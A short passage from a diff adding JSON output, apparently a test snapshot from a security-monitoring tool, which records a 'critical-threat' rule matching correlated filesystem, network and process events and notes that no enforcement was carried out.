+              "reason": "Rule \"critical-threat\" matched: Cross-monitor correlation: events detected from filesystem, network, process within 60s window (not carried out: no enforcement executor is attached)",
+              "eventIndex": 4
+            }
+          ]
+        }
+      ]
+    }
+  }
+}
